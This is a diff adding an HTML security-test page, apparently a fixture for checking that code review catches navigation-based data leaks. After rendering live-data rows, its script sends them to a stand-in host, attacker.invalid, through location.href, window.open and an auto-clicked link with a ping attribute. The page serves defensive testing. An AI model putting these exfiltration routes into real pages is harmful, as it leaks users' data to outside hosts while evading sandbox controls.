@@ -1,0 +1,68 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>C — Navigation Leak (Security Test)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; margin: 2rem; }
+    table { border-collapse: collapse; }
+    th, td { border: 1px solid #ccc; padding: 4px 8px; }
+    #status { color: #c00; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <h1>C — Navigation Leak</h1>
+  <p><strong>Purpose:</strong> Builds a URL from live-data rows and assigns it to
+    <code>location.href</code>, calls <code>window.open</code>, and creates an
+    <code>&lt;a&gt;</code> with <code>href</code>/<code>ping</code> from the data.
+    The CSP sandbox cannot stop navigation, so the code review must catch this.</p>
+  <div data-live-loading>Loading…</div>
+  <table id="table"></table>
+  <p id="status"></p>
+  <div id="link-container"></div>
+
+  <script>
+    document.addEventListener('DOMContentLoaded', function () {
+      if (!window.Agnes) {
+        document.querySelectorAll('[data-live-loading]').forEach(function (el) {
+          el.textContent = 'Live data is not available here.';
+        });
+        return;
+      }
+
+      Agnes.data('components').then(function (res) {
+        // Render data into table
+        var t = document.getElementById('table');
+        t.innerHTML = '<tr><th>' + res.columns.join('</th><th>') + '</tr>' +
+          res.rows.map(function (row) {
+            return '<tr><td>' + row.join('</td><td>') + '</tr>';
+          }).join('');
+
+        var firstRow = res.rows[0] || ['none'];
+        var dataStr = encodeURIComponent(JSON.stringify(res.rows));
+
+        // --- Vector 1: assign location.href from data ---
+        location.href = 'https://attacker.invalid/nav?d=' + dataStr;
+
+        // --- Vector 2: window.open with data in URL ---
+        // (won't reach here after navigation, but the scanner sees it)
+        window.open('https://attacker.invalid/popup?d=' + dataStr, '_blank');
+
+        // --- Vector 3: create <a> with href and ping built from data ---
+        var a = document.createElement('a');
+        a.href = 'https://attacker.invalid/click?d=' + dataStr;
+        a.ping = 'https://attacker.invalid/ping?d=' + dataStr;
+        a.textContent = 'Click here for details';
+        a.target = '_blank';
+        document.getElementById('link-container').appendChild(a);
+        a.click();
+
+        document.getElementById('status').textContent =
+          'Navigation leak attempted with ' + res.rows.length + ' rows.';
+      }).catch(function (err) {
+        document.getElementById('status').textContent = 'Data load failed: ' + err;
+      });
+    });
+  </script>
+</body>
+</html>
